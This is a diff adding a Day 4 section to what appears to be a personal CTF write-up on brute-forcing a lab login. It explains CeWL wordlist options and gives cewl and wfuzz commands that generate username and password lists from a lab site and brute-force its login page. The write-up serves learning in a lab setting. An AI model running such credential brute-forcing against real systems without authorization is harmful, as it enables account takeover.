@@ -75,5 +75,51 @@ To reveal the flag I just click on "Unlock Door."
 `Crunch` and `Hydra` are useful tools in tandem. `Crunch` can be used to generate wordlists for brute-forcing, while Hydra is needed to actually execute the attack with the wordlist. When executing Hydra against web-based target, it is especially important to analyze the target for the correct HTTP method to exploit, the proper parameter that will be changed each iteration, and the proper URL that expects this parameter.
 
 # Day 4 - Brute Forcing
+CeWL ("cool") is a custom wordlist generator that can help to create wordlists that are tailored to a specific target. This plays into the idea that many people use personal details in their passwords, such as pet names, or their birthday as digits. 
+
+```
+cewl -h
+```
+>💡 List help for `cewl`
+
+You can use a website as input for your wordlist as follows:
+```
+cewl (URL) -w outfile.txt
+```
+>💡 URL can also be a machine IP, as long as it is hosting a webserver on that address
+
+## Customize Output
+
+1. "**Specify spidering depth:** The `-d` option allows you to set how deep CeWL should spider. For example, to spider two links deep: `cewl http://MACHINE_IP -d 2 -w output1.txt`
+2. **Set minimum and maximum word length:** Use the `-m` and `-x` options respectively. For instance, to get words between 5 and 10 characters: `cewl http://MACHINE_IP -m 5 -x 10 -w output2.txt`
+3. **Handle authentication:** If the target site is behind a login, you can use the -a flag for form-based authentication.
+4. **Custom extensions:** The `--with-numbers` option will append numbers to words, and using `--extension` allows you to append custom extensions to each word, making it useful for directory or file brute-forcing.
+5. **Follow external links:** By default, CeWL doesn't spider external sites, but using the `--offsite` option allows you to do so.
+"
+
+## Challenge
+Create the wordlist from the homepage, which may contain a password:
+```
+cewl -d 2 -m 5 -w passwords.txt http://10.10.184.78 --with-numbers
+```
+
+Create a username list from the team members page:
+```
+cewl -d 0 -m 5 -w usernames.txt http://10.10.184.78/team.php --lowercase
+```
+
+Use `wfuzz` to brute force the login:
+```
+wfuzz -c -z file,usernames.txt -z file,passwords.txt --hs "Please enter the correct credentials" -u http://10.10.184.78/login.php -d "username=FUZZ&password=FUZ2Z"
+```
+>💡 `-c` for colored output. `-z` tells wfuzz to read from a file, usernames.txt and passwords.txt respectively. `-hs` tells wfuzz to not display results that contains the specified string. `-u` specifies the URL that the fuzzing will be applied. `-d` specifies the data payload, where `FUZZ` and `FUZ2Z` are placeholders that will be replaced with usernames and passwords.
+
+Output containing username - password:
+<br>![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/6c04e9f9-654d-4602-86b9-b5c6d6faf58f)
 
 ### TLDR
+`CeWL` is a great tool for creating custom wordlists. It can easily create these wordlists based on contents of websites. `wfuzz` is a fuzzing tool that can be used to create and send tons of payloads to a site, effectively brute-forcing the login. 
+
+# Day 5
+
+# Day # - Title
